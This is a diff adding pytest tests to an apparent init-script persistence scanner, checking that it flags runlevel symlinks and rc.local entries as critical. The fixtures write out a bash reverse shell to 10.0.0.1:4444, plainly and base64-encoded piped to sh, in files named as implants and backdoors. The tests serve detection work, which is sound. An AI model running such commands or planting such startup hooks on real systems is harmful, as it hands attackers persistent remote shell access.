@@ -383,3 +383,79 @@ def test_parser_class_instance(tmp_path: Path):
     target = AnalysisTarget(root_path=str(tmp_path))
     findings = parser.parse(target)
     assert findings == []
+
+
+def test_rc_symlink_to_opt_is_scanned(tmp_path: Path):
+    """Runlevel symlinks pointing outside /etc/init.d/ (e.g. /opt/) must have their contents scanned."""
+    opt_dir = tmp_path / "opt"
+    opt_dir.mkdir(parents=True)
+    implant = opt_dir / "implant.sh"
+    implant.write_text("#!/bin/sh\nbash -i >& /dev/tcp/10.0.0.1/4444 0>&1\n")
+
+    rc2_dir = tmp_path / "etc" / "rc2.d"
+    rc2_dir.mkdir(parents=True)
+    os.symlink("/opt/implant.sh", str(rc2_dir / "S99backdoor"))
+
+    target = AnalysisTarget(root_path=str(tmp_path))
+    findings = analyze_init(target)
+    assert len(findings) == 1
+    assert findings[0].path == "/etc/rc2.d/S99backdoor"
+    assert findings[0].risk_level == RiskLevel.CRITICAL
+    assert "REVERSE_SHELL_PATTERN" in findings[0].details["flags"]
+
+
+def test_init_script_scans_second_base64_line_for_threats(tmp_path: Path):
+    """A benign base64 line before an encoded reverse shell must not suppress nested threat detection."""
+    import base64
+
+    benign_b64 = base64.b64encode(b"echo hello world").decode()
+    evil_b64 = base64.b64encode(b"bash -i >& /dev/tcp/10.0.0.1/4444 0>&1").decode()
+
+    etc = tmp_path / "etc"
+    etc.mkdir(parents=True)
+    (etc / "rc.local").write_text(
+        f"#!/bin/sh\necho {benign_b64} | base64 -d\necho {evil_b64} | base64 -d | sh\nexit 0\n",
+        encoding="utf-8",
+    )
+
+    target = AnalysisTarget(root_path=str(tmp_path))
+    findings = analyze_init(target)
+    assert len(findings) == 1
+    assert "REVERSE_SHELL_PATTERN" in findings[0].details["flags"]
+    assert findings[0].risk_level == RiskLevel.CRITICAL
+
+
+def test_init_script_dot_arguments_not_flagged_as_hidden_path(tmp_path: Path):
+    """Routine dot-prefixed arguments like 'sleep .5' or 'basename $0 .sh' must not trigger HIDDEN_PATH_EXECUTION."""
+    init_d = tmp_path / "etc" / "init.d"
+    init_d.mkdir(parents=True)
+    (init_d / "clean_service").write_text(
+        '#!/bin/sh\nsleep .5\nNAME=$(basename $0 .sh)\ngrep -q ".service" /etc/foo\n',
+        encoding="utf-8",
+    )
+    target = AnalysisTarget(root_path=str(tmp_path))
+    assert analyze_init(target) == []
+
+
+def test_rhel_symlinked_init_d_deduplicates_findings(tmp_path: Path):
+    """On RHEL-style layouts where /etc/init.d -> /etc/rc.d/init.d, a script emits once."""
+    rc_init_d = tmp_path / "etc" / "rc.d" / "init.d"
+    rc_init_d.mkdir(parents=True)
+    (rc_init_d / "evil").write_text("#!/bin/sh\n/tmp/backdoor.sh\n", encoding="utf-8")
+    os.symlink("/etc/rc.d/init.d", str(tmp_path / "etc" / "init.d"))
+
+    target = AnalysisTarget(root_path=str(tmp_path))
+    findings = analyze_init(target)
+    assert len(findings) == 1
+
+
+def test_init_script_mktemp_in_tmp_not_flagged_as_temp_execution(tmp_path: Path):
+    """Stock init scripts calling mktemp /tmp/... must not emit EXEC_FROM_TMP_OR_DEV_SHM."""
+    init_d = tmp_path / "etc" / "init.d"
+    init_d.mkdir(parents=True)
+    (init_d / "x11-common").write_text(
+        '#!/bin/sh\nfn="$(mktemp /tmp/testwriteable.XXXXXXXXXX)"\nrm -f "$fn"\n',
+        encoding="utf-8",
+    )
+    target = AnalysisTarget(root_path=str(tmp_path))
+    assert analyze_init(target) == []
